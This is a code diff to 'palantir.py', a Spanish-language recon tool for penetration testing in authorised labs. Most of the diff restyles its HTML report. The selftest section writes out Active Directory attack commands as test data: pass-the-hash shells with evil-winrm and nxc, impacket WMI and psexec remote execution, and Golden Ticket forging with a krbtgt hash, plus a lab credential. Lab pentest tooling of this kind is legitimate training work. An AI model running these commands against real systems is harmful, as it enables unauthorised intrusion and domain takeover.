+.why{color:var(--faint);font-size:12px;margin:4px 0 0;padding-left:14px;border-left:2px solid var(--border2)}
+/* ---------- tables ---------- */
 table{width:100%;border-collapse:collapse;font-size:13px}
-th,td{text-align:left;padding:7px 10px;border-bottom:1px solid var(--border);vertical-align:top}
-th{color:var(--muted);text-transform:uppercase;font-size:11px;letter-spacing:.5px}
-td.p{color:var(--amber);font-weight:600;white-space:nowrap}
+th,td{text-align:left;padding:8px 11px;border-bottom:1px solid var(--border);vertical-align:top}
+th{color:var(--faint);text-transform:uppercase;font-size:10.5px;letter-spacing:.6px;font-weight:700}
+td.p{font-family:var(--mono);color:var(--amber);font-weight:600;white-space:nowrap}
+td.banner{font-family:var(--mono);color:var(--faint);font-size:11.5px;max-width:420px;
+white-space:normal;overflow-wrap:anywhere}
 .svc-open{color:var(--green)}.svc-unk{color:var(--yel)}
-.miss{color:var(--muted);font-size:12px;font-style:italic}
-footer{color:var(--muted);font-size:12px;text-align:center;padding:30px 0 40px}
-code{background:#0a0c0e;border:1px solid var(--border);border-radius:5px;padding:1px 5px}
-.hostbar{color:var(--muted);font-size:12px;margin:0 0 20px}
-.hostbar code{color:var(--amber2)}
-.prelim{display:flex;gap:10px;align-items:baseline;background:#2a1f05;
-border:1px solid #5c470f;color:var(--amber2);border-radius:10px;
-padding:11px 15px;margin:0 0 18px;font-size:12.5px}
+.miss{color:var(--muted);font-size:12px}
+/* ---------- misc ---------- */
+footer{color:var(--faint);font-size:12px;text-align:center;padding:34px 0 46px;
+border-top:1px solid var(--border);margin-top:28px}
+code{background:var(--bg2);border:1px solid var(--border);border-radius:5px;padding:1px 5px;font-size:.92em;overflow-wrap:anywhere}
+.prelim{display:flex;gap:11px;align-items:baseline;background:linear-gradient(90deg,var(--high-bg),var(--panel) 70%);
+border:1px solid var(--high-bd);color:var(--amber2);border-radius:var(--radius);
+padding:12px 16px;margin:0 0 18px;font-size:12.5px}
 .prelim .spin{animation:pal-spin 1.2s linear infinite;display:inline-block}
 @keyframes pal-spin{to{transform:rotate(360deg)}}
-.toc{display:flex;flex-wrap:wrap;gap:6px;align-items:center;margin:0 0 16px}
-.toc .lbl{color:var(--muted);font-size:12px;margin-right:2px}
-.toc a{display:inline-flex;align-items:center;gap:6px;background:var(--panel);
-border:1px solid var(--border);border-radius:999px;padding:3px 11px;font-size:12px;
-color:var(--fg)}
+/* ---------- controls + toc ---------- */
+.controls{position:sticky;top:57px;z-index:15;display:flex;gap:10px;align-items:center;flex-wrap:wrap;
+margin:0 0 16px;padding:11px 0;background:linear-gradient(180deg,var(--bg) 80%,transparent)}
+.toolbar{display:flex;gap:10px;align-items:center;flex-wrap:wrap;flex:1}
+.toolbar input{flex:1;min-width:190px;background:var(--panel);border:1px solid var(--border);
+color:var(--fg);border-radius:8px;padding:9px 13px;font:inherit;font-size:13px}
+.toolbar input:focus{outline:none;border-color:var(--amber-dim)}
+.btn{background:var(--panel2);border:1px solid var(--border2);color:var(--fg);
+border-radius:8px;padding:9px 13px;cursor:pointer;font-family:var(--sans);font-size:12.5px}
+.btn:hover{border-color:var(--amber);color:var(--amber2)}
+.toc{display:flex;flex-wrap:wrap;gap:7px;align-items:center;margin:0 0 18px}
+.toc .lbl{color:var(--faint);font-size:11px;text-transform:uppercase;letter-spacing:.5px;margin-right:2px}
+.toc a{display:inline-flex;align-items:center;gap:7px;background:var(--panel);
+border:1px solid var(--border);border-radius:999px;padding:5px 12px;font-size:12px;color:var(--fg)}
 .toc a:hover{border-color:var(--amber);text-decoration:none}
-.toc a .n{background:var(--panel2);color:var(--muted);border-radius:999px;
-padding:0 7px;font-size:11px}
-.copy{margin-left:8px;padding:0 7px;font:inherit;font-size:11px;line-height:1.7;
-color:var(--muted);background:var(--panel2);border:1px solid var(--border);
+.toc a .n{font-family:var(--mono);background:var(--panel3);color:var(--muted);border-radius:999px;
+padding:0 7px;font-size:10.5px}
+.copy{margin-left:8px;padding:1px 7px;font-family:var(--mono);font-size:11px;line-height:1.7;
+color:var(--muted);background:var(--panel2);border:1px solid var(--border2);
 border-radius:6px;cursor:pointer;vertical-align:middle}
 .copy:hover{border-color:var(--amber);color:var(--amber2)}
 .copy.ok{color:var(--green);border-color:var(--green)}
 .next li .copy{margin-left:6px}
+/* ---------- back to top ---------- */
+#toTop{position:fixed;right:22px;bottom:22px;z-index:40;width:42px;height:42px;border-radius:50%;
+background:var(--panel2);border:1px solid var(--border2);color:var(--amber);font-size:17px;
+cursor:pointer;opacity:0;pointer-events:none;transition:opacity .2s;box-shadow:var(--shadow)}
+#toTop.on{opacity:1;pointer-events:auto}
+#toTop:hover{border-color:var(--amber)}
+/* ---------- impresión / export a PDF ---------- */
+@media print{header,.controls{position:static;backdrop-filter:none}
+#toTop,.copy,.btn,.toolbar input,.sevbar{display:none}
+.card,.f,.cmd,.tip,pre,details{break-inside:avoid}
+pre{max-height:none}a{color:inherit}}
+@media(max-width:620px){.wrap{padding:18px 15px 8px}header{padding:11px 15px}.hexpo{margin-left:0}
+.cards{grid-template-columns:repeat(auto-fit,minmax(118px,1fr));gap:9px}
+.card .n{font-size:23px}
+/* tablas anchas (banners, exploits): desplazan dentro de su caja, no empujan la página */
+table{display:block;overflow-x:auto;-webkit-overflow-scrolling:touch}
+td.banner{max-width:240px}}
 """
 
 HTML_JS = """
-const q=document.getElementById('filter');
-if(q){q.addEventListener('input',()=>{const v=q.value.toLowerCase();
-document.querySelectorAll('details.proto').forEach(d=>{
-d.style.display=d.innerText.toLowerCase().includes(v)?'':'none';});});}
-document.getElementById('expand').onclick=()=>document.querySelectorAll('details').forEach(d=>d.open=true);
-document.getElementById('collapse').onclick=()=>document.querySelectorAll('details').forEach(d=>d.open=false);
-// Índice: abre el <details> destino (y sus ancestros) antes de hacer scroll.
-function palOpen(id){const el=document.getElementById(id);if(!el)return;
-let n=el;while(n){if(n.tagName==='DETAILS'){n.open=true;}n=n.parentElement;}
-el.scrollIntoView({behavior:'smooth',block:'start'});}
-document.querySelectorAll('nav.toc a[href^="#"]').forEach(a=>{a.addEventListener('click',e=>{
-e.preventDefault();const id=a.getAttribute('href').slice(1);palOpen(id);
-try{history.replaceState(null,'','#'+id);}catch(_){}});});
-if(location.hash.length>1){palOpen(location.hash.slice(1));}
-// Copiar comando al portapapeles (con fallback para file:// sin navigator.clipboard).
+// Copiar texto al portapapeles (con fallback para file:// sin navigator.clipboard).
 function palCopy(t,done){if(navigator.clipboard&&navigator.clipboard.writeText){
 navigator.clipboard.writeText(t).then(done,()=>palCopyFb(t,done));}else{palCopyFb(t,done);}}
 function palCopyFb(t,done){try{const ta=document.createElement('textarea');ta.value=t;
@@ -16063,6 +16234,48 @@ document.execCommand('copy');document.body.removeChild(ta);done();}catch(_){}}
 document.querySelectorAll('button.copy').forEach(b=>{b.addEventListener('click',()=>{
 palCopy(b.dataset.cmd||'',()=>{const o=b.textContent;b.textContent='✓';b.classList.add('ok');
 setTimeout(()=>{b.textContent=o;b.classList.remove('ok');},1200);});});});
+// Filtro de texto: oculta secciones por protocolo que no casen.
+const q=document.getElementById('filter');
+if(q){q.addEventListener('input',()=>{const v=q.value.toLowerCase();
+document.querySelectorAll('details.proto').forEach(d=>{
+d.style.display=d.innerText.toLowerCase().includes(v)?'':'none';});});}
+const be=document.getElementById('expand');
+if(be)be.onclick=()=>document.querySelectorAll('details').forEach(d=>d.open=true);
+const bc=document.getElementById('collapse');
+if(bc)bc.onclick=()=>document.querySelectorAll('details').forEach(d=>d.open=false);
+// Copiar TODOS los comandos sugeridos (en orden de aparición, sin repetir) — para pegar el plan
+// de ataque entero en la terminal de un tirón.
+const ca=document.getElementById('copyall');
+if(ca)ca.onclick=()=>{const seen=new Set(),cmds=[];
+document.querySelectorAll('button.copy').forEach(b=>{const c=(b.dataset.cmd||'').trim();
+if(c&&!seen.has(c)){seen.add(c);cmds.push(c);}});
+palCopy(cmds.join('\\n'),()=>{const o=ca.textContent;ca.textContent='✓ '+cmds.length+' copiados';
+ca.classList.add('ok');setTimeout(()=>{ca.textContent=o;ca.classList.remove('ok');},1400);});};
+// Filtro por severidad: los chips bajo «Hallazgos accionables» muestran/ocultan filas .f por
+// data-sev (OR entre chips activos). Al activar un filtro se despliegan los <details> que
+// contienen filas que casan, para no esconder resultados tras secciones plegadas.
+const sevbar=document.getElementById('sevbar');
+if(sevbar){const chips=[...sevbar.querySelectorAll('.sevchip')];const active=new Set();
+function applySev(){const on=active.size>0;
+chips.forEach(c=>c.classList.toggle('off',on&&!active.has(c.dataset.sev)));
+document.querySelectorAll('.f[data-sev]').forEach(f=>{
+const show=!on||active.has(f.dataset.sev);f.style.display=show?'':'none';
+if(show&&on){let n=f.parentElement;while(n){if(n.tagName==='DETAILS')n.open=true;n=n.parentElement;}}});}
+chips.forEach(c=>c.addEventListener('click',()=>{const s=c.dataset.sev;
+if(active.has(s))active.delete(s);else active.add(s);applySev();}));}
+// Índice: abre el <details> destino (y sus ancestros) antes de hacer scroll.
+function palOpen(id){const el=document.getElementById(id);if(!el)return;
+let n=el;while(n){if(n.tagName==='DETAILS'){n.open=true;}n=n.parentElement;}
+el.scrollIntoView({behavior:'smooth',block:'start'});}
+document.querySelectorAll('nav.toc a[href^="#"]').forEach(a=>{a.addEventListener('click',e=>{
+e.preventDefault();const id=a.getAttribute('href').slice(1);palOpen(id);
+try{history.replaceState(null,'','#'+id);}catch(_){}});});
+if(location.hash.length>1){palOpen(location.hash.slice(1));}
+// Botón «subir»: aparece al bajar, vuelve arriba con scroll suave.
+const toTop=document.getElementById('toTop');
+if(toTop){const onsc=()=>toTop.classList.toggle('on',window.scrollY>400);
+window.addEventListener('scroll',onsc,{passive:true});onsc();
+toTop.addEventListener('click',()=>window.scrollTo({top:0,behavior:'smooth'}));}
 """
 
 
@@ -16099,9 +16312,10 @@ def _html_findings_block(findings, group=False):
     rows = []
     for sev, txt in ordered:
         conf = _confidence_for(sev, txt)   # confianza ORTOGONAL a la severidad (ver _confidence_for)
-        rows.append(f'<div class="f"><span class="badge {sev}">{sev.upper()}</span>'
+        rows.append(f'<div class="f sev-{sev}" data-sev="{sev}"><div class="tags">'
+                    f'<span class="badge {sev}">{sev.upper()}</span>'
                     f'<span class="conf c-{conf}" title="confianza: {_CONF_DISP[conf]}">{_CONF_DISP[conf]}</span>'
-                    f'<span>{_h(txt)}</span></div>')
+                    f'</div><span class="ftext">{_h(txt)}</span></div>')
     return '<div class="findings">' + "".join(rows) + "</div>"
 
 
@@ -16221,11 +16435,14 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
     sev_counts = {}
     for s, _ in all_findings:
         sev_counts[s] = sev_counts.get(s, 0) + 1
+    _sevcol = {"critica": "var(--crit)", "alta": "var(--high)", "media": "var(--med)",
+               "info": "var(--info)", "baja": "var(--low)"}
     sev_bar_inner = "".join(
-        f'<span class="badge {k}">{sev_counts[k]} {lbl}</span>'
+        f'<span class="sevchip" data-sev="{k}"><span class="d" style="background:{_sevcol[k]}"></span>{sev_counts[k]} {lbl}</span>'
         for k, lbl in (("critica", "críticas"), ("alta", "altas"), ("media", "medias"),
                        ("info", "info"), ("baja", "bajas")) if sev_counts.get(k))
-    sev_bar_html = f'<div class="sevbar">{sev_bar_inner}</div>' if sev_bar_inner else ""
+    sev_bar_html = (f'<div class="sevbar" id="sevbar" title="clic para filtrar por severidad">'
+                    f'{sev_bar_inner}</div>') if sev_bar_inner else ""
 
     # Accionables (crítica/alta) arriba y SIEMPRE visibles; el resto (media/info/baja: resúmenes de
     # exploits por versión, destacados NSE, notas) se pliega en «Contexto» para no ahogar lo que hay
@@ -16241,17 +16458,24 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
     n_crit = sum(1 for s, _ in all_findings if s == "critica")
     n_protos = len(_group_footprints_by_protocol(footprints))
     _pt = _posture_score(all_findings)
+    _band = (_pt["band"] or "").lower()
+    # color de la banda de exposición (lo reusa también la cabecera): crítica→rojo, alta→naranja,
+    # media→amarillo, resto (baja/buena/mínima: poco expuesto)→verde.
+    _bandcol = ("var(--crit)" if "crít" in _band or "crit" in _band
+                else "var(--high)" if "alta" in _band
+                else "var(--med)" if "media" in _band else "var(--green)")
+    _meter = f'<div class="meter"><i style="width:{_pt["score"]}%;background:{_bandcol}"></i></div>'
     cards = [
-        ("Puertos abiertos", len(services)),
-        ("Protocolos", n_protos),
-        ("Críticas", n_crit),
-        ("Altas", n_alta),
-        ("Hallazgos", len(all_findings)),
-        (f"Exposición · {_pt['band']}", f"{_pt['score']}/100"),
+        ("Puertos abiertos", len(services), "", ""),
+        ("Protocolos", n_protos, "", ""),
+        ("Críticas", n_crit, "sev-critica" if n_crit else "", ""),
+        ("Altas", n_alta, "sev-alta" if n_alta else "", ""),
+        ("Hallazgos", len(all_findings), "", ""),
+        (f"Exposición · {_pt['band']}", f"{_pt['score']}/100", "accent", _meter),
     ]
     cards_html = "".join(
-        f'<div class="card"><div class="n">{n}</div><div class="l">{_h(l)}</div></div>'
-        for l, n in cards)
+        f'<div class="card {cls}"><div class="n">{n}</div><div class="l">{_h(l)}</div>{meter}</div>'
+        for l, n, cls, meter in cards)
 
     rows = []
     for p in sorted(services, key=lambda x: (x["proto"], x["port"])):
@@ -16267,7 +16491,7 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
             f'<tr><td class="p">{p["port"]}/{p["proto"]}</td>'
             f'<td class="{st_cls}">{_h(st)}</td>'
             f'<td class="{cls}">{_h(p["name"] or "?")}</td>'
-            f'<td>{_h(ver)}</td><td class="miss">{_h(p.get("banner",""))}</td></tr>')
+            f'<td>{_h(ver)}</td><td class="banner">{_h(p.get("banner",""))}</td></tr>')
     ports_tbl = ('<table><tr><th>Puerto</th><th>Estado</th><th>Servicio</th><th>Versión</th><th>Banner</th></tr>'
                  + "".join(rows) + "</table>")
 
@@ -16402,7 +16626,8 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
     # específico conocido (extra_domain, o el primer hostname propio descubierto) junto al
     # dominio AD base, si los hay — para no tener que bajar a /etc/hosts solo para saber en
     # qué dominio estamos.
-    hostname_disp = extra_domain or next((d for d in names if base_domain(d) != d), None)
+    hostname_disp = extra_domain or next(
+        (d for d in names if base_domain(d) != d and not _is_ad_dns_artifact(d)), None)
     ad_domain_disp = next((d for d in names if base_domain(d) == d), None)
     title_extra = f" ({_h(hostname_disp)})" if hostname_disp and hostname_disp != ad_domain_disp else ""
     sub_domain = f" · dominio {_h(ad_domain_disp)}" if ad_domain_disp else ""
@@ -16445,13 +16670,15 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
             # protocolo — revisa que apliquen). Solo cuando hay comando que calificar.
             _lbl = ""
             if w["cmds"]:
-                _lbl = ('<span class="svc-open"> ·dirigido</span>' if w.get("targeted")
-                        else '<span class="miss"> ·genérico</span>')
-            items.append(f'<div class="f"><span class="badge {w["sev"]}">{w["sev"].upper()}</span>'
-                         f'<div style="flex:1"><div>{_h(w["title"])}{_lbl}</div>{cmds}{tip_html}</div></div>')
-        _qw_more = (f'<div class="f" style="opacity:.7">… y {len(wins) - 12} más '
+                _lbl = (' <span class="dirigido">·dirigido</span>' if w.get("targeted")
+                        else ' <span class="generico">·genérico</span>')
+            items.append(f'<div class="f sev-{w["sev"]}" data-sev="{w["sev"]}">'
+                         f'<span class="badge {w["sev"]}">{w["sev"].upper()}</span>'
+                         f'<div class="ftext"><div>{_h(w["title"])}{_lbl}</div>{cmds}{tip_html}</div></div>')
+        _qw_more = (f'<div class="f" style="opacity:.7;grid-template-columns:1fr">… y {len(wins) - 12} más '
                     '(ver la sección de Hallazgos más abajo)</div>' if len(wins) > 12 else '')
-        qw_html = (f'<h3 style="margin-top:0">★ Quick wins ({len(wins)})</h3>'
+        qw_html = ('<h2 class="sec"><span class="star">★</span>Quick wins '
+                   f'<span class="ct">({len(wins)})</span></h2>'
                    '<div class="findings">' + "".join(items) + _qw_more + '</div>')
 
     # Índice (#9): enlaces de salto a cada sección. Orden visual: puertos → protocolos
@@ -16499,30 +16726,50 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
     else:
         adcs_html = ""
 
+    _prelim_txt = ((" · preliminar (recon en curso)" if no_fuzz else " · preliminar (fuzzing en curso)")
+                   if preliminary else "")
+    legend_html = (
+        '<div class="legend">'
+        '<span class="grp"><span class="glbl">severidad</span>'
+        '<span class="it"><span class="sw" style="background:var(--crit)"></span>crítica</span>'
+        '<span class="it"><span class="sw" style="background:var(--high)"></span>alta</span>'
+        '<span class="it"><span class="sw" style="background:var(--med)"></span>media</span>'
+        '<span class="it"><span class="sw" style="background:var(--info)"></span>info</span></span>'
+        '<span class="grp"><span class="glbl">confianza</span>'
+        '<span class="it"><span class="conf c-confirmado">CONFIRMADO</span> observado</span>'
+        '<span class="it"><span class="conf c-inferido">INFERIDO</span> deducido</span>'
+        '<span class="it"><span class="conf c-heuristico">HEURÍSTICO</span> a validar</span></span>'
+        '<span class="grp"><span class="glbl">comando</span>'
+        '<span class="it"><span class="dirigido">·dirigido</span> explota el hallazgo</span>'
+        '<span class="it"><span class="generico">·genérico</span> paso del protocolo</span></span>'
+        '</div>')
     return f"""<!DOCTYPE html>
 <html lang="es"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">{refresh_meta}
 <title>palantir · {_h(ip)}{" · preliminar" if preliminary else ""}</title><style>{HTML_CSS}</style></head>
 <body>
 <header>
-  <h1>palantir <span>· recon de {_h(ip)}{title_extra}</span></h1>
-  <div class="sub">generado {_h(when)}{(" · preliminar (recon en curso)" if no_fuzz else " · preliminar (fuzzing en curso)") if preliminary else ""}{sub_domain}</div>
+  <div class="brand"><span class="dot"></span>palantir</div>
+  <div class="hmeta">recon de <b>{_h(ip)}{title_extra}</b>{sub_domain}<br>generado {_h(when)}{_prelim_txt}</div>
+  <div class="hexpo"><span class="expo-chip"><span class="dotc" style="background:{_bandcol}"></span>Exposición {_pt['score']}/100 · {_h(_pt['band'])}</span></div>
 </header>
 <div class="wrap">
   <div class="cards">{cards_html}</div>
   {hostbar}
+  {legend_html}
   {prelim_banner}
   {qw_html}
-  <h3{' style="margin-top:0"' if not qw_html else ''}>★ Hallazgos accionables ({len(actionable)})</h3>
+  <h2 class="sec"><span class="star">★</span>Hallazgos accionables <span class="ct">({len(actionable)})</span></h2>
   {sev_bar_html}
   {_html_findings_block(actionable) or '<p class="miss">Sin hallazgos críticos ni altos — mira «Contexto» más abajo.</p>'}
   {context_html}
   {nav_html}
-  <div class="toolbar">
+  <div class="controls"><div class="toolbar">
     <input id="filter" placeholder="filtrar protocolos / texto…">
     <button class="btn" id="expand">Expandir todo</button>
     <button class="btn" id="collapse">Colapsar todo</button>
-  </div>
+    <button class="btn" id="copyall" title="copia todos los comandos sugeridos, sin repetir">Copiar comandos</button>
+  </div></div>
   <details open id="sec-ports"><summary>Puertos y servicios <span class="pill">{len(services)}</span></summary>
     <div class="body">{ports_tbl}</div></details>
   {"".join(fp_html)}
@@ -16534,6 +16781,7 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
   {method_html}
   <footer>palantir.py v{__version__} · recon guiado por Nmap · uso solo en objetivos autorizados (labs HTB/CPTS)</footer>
 </div>
+<button id="toTop" title="Subir" aria-label="Subir">↑</button>
 <script>{HTML_JS}</script>
 </body></html>"""
 
@@ -16552,7 +16800,8 @@ def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vho
                    preliminary=False, no_fuzz=False):
     """Informe en Markdown (report.md) para pegar directamente en las notas/writeups."""
     names = sorted(set(domains) | ({extra_domain} if extra_domain else set()))
-    hostname_disp = extra_domain or next((d for d in names if base_domain(d) != d), None)
+    hostname_disp = extra_domain or next(
+        (d for d in names if base_domain(d) != d and not _is_ad_dns_artifact(d)), None)
     ad_domain_disp = next((d for d in names if base_domain(d) == d), None)
     title_extra = f" ({hostname_disp})" if hostname_disp and hostname_disp != ad_domain_disp else ""
     sub_domain = f" · dominio {ad_domain_disp}" if ad_domain_disp else ""
@@ -17516,6 +17765,34 @@ def selftest():
     ])
     assert _ffh2[0][0] == "info" and "3 ruta(s)/fichero(s)" in _ffh2[0][1]
     assert _ffh2[1] == ("media", "ffuf 80: 2 ruta(s) con pinta interesante — /admin, /.git/HEAD")
+
+    # #23: catch-all collapse. Un server que devuelve el MISMO status (500 el típico) a casi
+    # cualquier ruta dejaba decenas de miles de filas de ruido en web_hits/findings.json/informe
+    # (caso real: 163 897 rutas '500' idénticas → findings.json de 15 MB). _collapse_catchall_hits
+    # colapsa ese status dominante a una sola fila-resumen, conservando los hits reales de otros
+    # status y una muestra de los de longitud atípica.
+    _cc_small = [{"path": f"p{i}", "status": 500, "length": 9} for i in range(10)]
+    assert _collapse_catchall_hits(_cc_small) is _cc_small            # bajo min_count → intacto
+    _cc_noise = ([{"path": f"n{i}", "status": 500, "length": 9} for i in range(95)]
+                 + [{"path": f"real{i}", "status": 200, "length": 100 + i} for i in range(5)])
+    _cc_out = _collapse_catchall_hits(_cc_noise)
+    assert len(_cc_out) == 6, _cc_out                                # 5 reales (200) + 1 resumen
+    assert sum(1 for h in _cc_out if h["status"] == 200) == 5        # los 200 reales intactos
+    _cc_sum = [h for h in _cc_out if h.get("catchall")]
+    assert len(_cc_sum) == 1 and _cc_sum[0]["catchall"] == 95 and _cc_sum[0]["status"] == 500
+    assert "catch-all" in _cc_sum[0]["path"]
+    # longitud ATÍPICA dentro del status dominante → se conserva como muestra (posible error real)
+    _cc_aty = ([{"path": f"n{i}", "status": 500, "length": 9} for i in range(90)]
+               + [{"path": "weird", "status": 500, "length": 4242}]
+               + [{"path": "ok", "status": 200, "length": 100}])
+    _cc_aty_out = _collapse_catchall_hits(_cc_aty)
+    assert any(h.get("length") == 4242 and h["status"] == 500 for h in _cc_aty_out), _cc_aty_out
+    assert [h for h in _cc_aty_out if h.get("catchall")][0]["catchall"] == 90  # 91 masa − 1 atípico
+    # status dominante en nº absoluto pero NO en fracción (~50/50) → no se toca
+    _cc_even = ([{"path": f"a{i}", "status": 200, "length": i} for i in range(50)]
+                + [{"path": f"b{i}", "status": 403, "length": i} for i in range(50)])
+    assert _collapse_catchall_hits(_cc_even) is _cc_even             # 50/100 < 90% → intacto
+
     # detección de IIS para el mini-recon web
     assert _is_iis(fake(product="Microsoft IIS httpd", version="10.0"))
     assert _is_iis(fake(name="http", **{"http-headers": "X-Powered-By: ASP.NET"}))
@@ -20070,14 +20347,42 @@ def selftest():
     _fh_admin = _fp("reuse-ldap", "x", [389])
     _stash_valid_cred(_fh_admin, "Administrator", "8982babd4da89d33210779a6c5b078bd", True, admin=True)
     _fill_cred_placeholder([_fh_anon, _fh_admin])
-    assert _fh_anon["next"][0] == "evil-winrm -i 172.16.7.50 -u USER -p PASS   # shell cuando tengas credenciales válidas"   # sin credencial de CONTRASEÑA en este test, la plantilla queda intacta
-    assert _fh_anon["next"][1] == "evil-winrm -i 172.16.7.50 -u Administrator -H 8982babd4da89d33210779a6c5b078bd   # shell con hash NTLM (pass-the-hash)", _fh_anon["next"][1]
-    assert "DOMINIO/USER:PASS@" in _fh_anon["next"][2]   # intacta: sin credencial de contraseña en este test
-    assert _fh_anon["next"][3] == "impacket-wmiexec -hashes :8982babd4da89d33210779a6c5b078bd DOMINIO/Administrator@172.16.7.50   # RCE por WMI con hash NTLM (pass-the-hash)", _fh_anon["next"][3]
-    assert "/u:Administrator /pth:8982babd4da89d33210779a6c5b078bd" in _fh_anon["next"][5], _fh_anon["next"][5]
-    assert _fh_anon["next"][6] == "nxc smb 172.16.7.50 -u Administrator -H 8982babd4da89d33210779a6c5b078bd -x whoami   # ejecución remota con hash NTLM", _fh_anon["next"][6]
+    # P3 simétrico: solo hay HASH (sin plaintext) → las líneas de CONTRASEÑA con placeholder se
+    # ELIMINAN (el operador no tiene contraseña que poner); quedan solo las PtH, con usuario y hash
+    # reales. Antes se dejaban intactas, camufladas entre los comandos ya rellenados con el hash.
+    assert not any(tok in n for n in _fh_anon["next"]
+                   for tok in ("-u USER -p PASS", "DOMINIO/USER:PASS@", "/u:USER /p:PASS")), _fh_anon["next"]
+    assert not any("USER" in n or "HASH" in n for n in _fh_anon["next"]), _fh_anon["next"]   # nada queda con placeholder
+    _fh_join = "\n".join(_fh_anon["next"])
+    assert "evil-winrm -i 172.16.7.50 -u Administrator -H 8982babd4da89d33210779a6c5b078bd   # shell con hash NTLM (pass-the-hash)" in _fh_join, _fh_anon["next"]
+    assert "impacket-wmiexec -hashes :8982babd4da89d33210779a6c5b078bd DOMINIO/Administrator@172.16.7.50   # RCE por WMI con hash NTLM (pass-the-hash)" in _fh_join, _fh_anon["next"]
+    assert "xfreerdp /v:172.16.7.50 /u:Administrator /pth:8982babd4da89d33210779a6c5b078bd +clipboard /cert:ignore" in _fh_join, _fh_anon["next"]
+    assert "nxc smb 172.16.7.50 -u Administrator -H 8982babd4da89d33210779a6c5b078bd -x whoami   # ejecución remota con hash NTLM" in _fh_join, _fh_anon["next"]
     for _fpr in (_fh_anon, _fh_admin):
         assert "_valid_cred_hash" not in _fpr and "_valid_cred_hash_admin" not in _fpr
+
+    # P3 primario (bug real Sauna): solo PLAINTEXT confirmado (fsmith:Thestrokes23), ningún hash →
+    # la línea '-u USER -H HASH' (pass-the-hash) se ELIMINA, no se deja con placeholder. La de
+    # contraseña se rellena con la credencial real.
+    _fp3 = _fp("winrm", "WinRM", [5985])
+    _fp3["next"] = [
+        "evil-winrm -i 10.129.95.180 -u USER -p PASS   # shell cuando tengas credenciales válidas",
+        "evil-winrm -i 10.129.95.180 -u USER -H HASH   # shell con hash NTLM (pass-the-hash)",
+        "nxc smb 10.129.95.180 -u USER -H HASH -x whoami   # ejecución remota con hash NTLM",
+    ]
+    _fp3_admin = _fp("reuse-winrm", "x", [5985])
+    _stash_valid_cred(_fp3_admin, "fsmith", "Thestrokes23", False, admin=True)
+    _fill_cred_placeholder([_fp3, _fp3_admin])
+    assert _fp3["next"] == ["evil-winrm -i 10.129.95.180 -u fsmith -p Thestrokes23   # shell cuando tengas credenciales válidas"], _fp3["next"]
+    assert not any("-H HASH" in n for n in _fp3["next"]), _fp3["next"]   # ninguna línea PtH sin hash real
+
+    # P3 anónimo: sin NINGUNA credencial, el 'menú' de contraseña se mantiene (guía) pero las
+    # variantes PtH se van igual (tampoco ejecutables sin hash).
+    _fp3b = _fp("winrm", "WinRM", [5985])
+    _fp3b["next"] = ["evil-winrm -i 10.0.0.9 -u USER -p PASS   # cuando tengas credenciales",
+                     "evil-winrm -i 10.0.0.9 -u USER -H HASH   # con hash NTLM (pass-the-hash)"]
+    _fill_cred_placeholder([_fp3b])
+    assert _fp3b["next"] == ["evil-winrm -i 10.0.0.9 -u USER -p PASS   # cuando tengas credenciales"], _fp3b["next"]
     # #70: una contraseña con ESPACIO/'/$ se quota en TODAS las formas (xfreerdp/SOAPy/impacket),
     # no solo en -u/-p — antes rompía esos comandos al pegarlos.
     _fc70 = {"proto": "winrm", "ports": [5985], "steps": [], "findings": [], "missing": [],
@@ -21017,7 +21322,13 @@ def selftest():
     assert any("raiseChild.py" in n and "child.corp.local/wley" in n and "corp.local" in n for n in _chfind["next"])
     assert any("dacledit.py" in n and "DC=child,DC=corp,DC=local" in n for n in _chfind["next"])
     assert any("-M badsuccessor" in n and "Windows Server 2025" in n for n in _chfind["next"])
-    assert any("ticketer.py" in n and "16e26ba33e455a8c338142af8d89ffbc" in n and "DOMAIN_SID" in n for n in _chfind["next"])
+    # P7-A: Golden Ticket = cadena MANUAL completa con el hash de krbtgt ya puesto — forjar (ticketer
+    # con el SID del dominio) → usar (psexec -k con el .ccache), más cómo sacar el SID (lookupsid).
+    assert any("impacket-ticketer" in n and "16e26ba33e455a8c338142af8d89ffbc" in n and "DOMAIN_SID" in n
+               and "-domain child.corp.local" in n for n in _chfind["next"]), _chfind["next"]
+    assert any("impacket-lookupsid" in n for n in _chfind["next"]), _chfind["next"]            # cómo sacar el domain SID
+    assert any("KRB5CCNAME=Administrator.ccache" in n and "impacket-psexec -k -no-pass" in n
+               for n in _chfind["next"]), _chfind["next"]                                       # usar el ticket forjado
     assert any("Password123" in n for n in _chfind["next"])   # dacledit.py la lleva en la URL, en claro por defecto
 
     # Mismo escenario pero con is_hash=True: addcomputer.py/rbcd.py/dacledit.py deben llevar
@@ -22546,11 +22857,29 @@ def selftest():
                    "findings": [("critica", f"hallazgo crítico número {i}")], "next": [], "missing": []}
                   for i in range(20)]
     _doc_many = build_html("10.0.0.1", [], {}, _many_fprs, [], [], {}, [], None, "2026-01-01 00:00")
-    assert "★ Quick wins (20)" in _doc_many, _doc_many
+    assert 'Quick wins <span class="ct">(20)</span>' in _doc_many, _doc_many   # cabecera: total sin recortar
     assert "… y 8 más" in _doc_many, _doc_many   # 20 - 12 = 8
     _md_many = build_markdown("10.0.0.1", [], {}, _many_fprs, [], [], {}, [], None, "2026-01-01 00:00")
     assert "## ★ Quick wins (20)" in _md_many, _md_many
     assert "… y 5 más" in _md_many, _md_many     # 20 - 15 = 5
+
+    # #22 (operador real): el hostname de la CABECERA no puede ser una zona DNS que AD crea sola
+    # (DomainDnsZones/ForestDnsZones/_msdcs). Sauna salía titulada 'domaindnszones.egotistical-bank
+    # .local' en vez de 'sauna...' solo porque ordena antes alfabéticamente. _is_ad_dns_artifact las
+    # descarta como ETIQUETA de host (el FQDN sigue en la línea /etc/hosts, que es válida).
+    assert _is_ad_dns_artifact("DomainDnsZones.egotistical-bank.local")
+    assert _is_ad_dns_artifact("forestdnszones.corp.local") and _is_ad_dns_artifact("_msdcs.corp.local")
+    assert not _is_ad_dns_artifact("sauna.egotistical-bank.local")
